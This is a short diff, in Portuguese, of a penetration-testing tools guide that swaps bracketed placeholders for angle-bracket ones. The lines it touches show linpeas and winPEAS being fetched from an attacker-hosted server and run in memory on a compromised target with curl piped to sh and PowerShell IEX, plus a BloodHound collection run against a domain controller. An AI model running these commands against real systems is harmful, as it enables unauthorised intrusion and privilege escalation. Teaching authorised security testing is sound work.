@@ -58,15 +58,15 @@ Reúne ferramentas que mostram como permissões, configurações e credenciais p
 python3 -m http.server 8080
 
 # Download e execução direta em memória no alvo comprometido (Linux), sem gravação em disco
-curl -s [http://IP_atacante:8080/linpeas.sh] | sh
+curl -s http://<seu_ip>:8080/linpeas.sh | sh
 
 # Execução de todas as verificações, com saída em arquivo (-a é mais demorado e ruidoso: também testa senhas comuns nas contas locais)
-./linpeas.sh -a > [saida_linpeas.txt]
+./linpeas.sh -a > <arquivo>
 ```
 
 ```powershell
 # Execução do equivalente Windows (via PowerShell) diretamente em memória
-powershell -c "IEX(New-Object Net.WebClient).DownloadString('http://[IP_atacante]:8080/winPEAS.ps1')"
+powershell -c "IEX(New-Object Net.WebClient).DownloadString('http://<seu_ip>:8080/winPEAS.ps1')"
 ```
 
 **Exemplo de uso:**
@@ -237,7 +237,7 @@ sudo bloodhound-stop
 
 ```bash
 # Coleta remota de dados via Python (bloodhound-ce-python), útil quando não há execução direta em um host Windows
-bloodhound-ce-python -u [usuario] -p [senha] -d [dominio.local] -ns [IP_do_DC] -c All
+bloodhound-ce-python -u <usuario> -p <senha> -d <dominio> -ns <controlador_de_dominio> -c All
 ```
 
 **Exemplo de uso:**
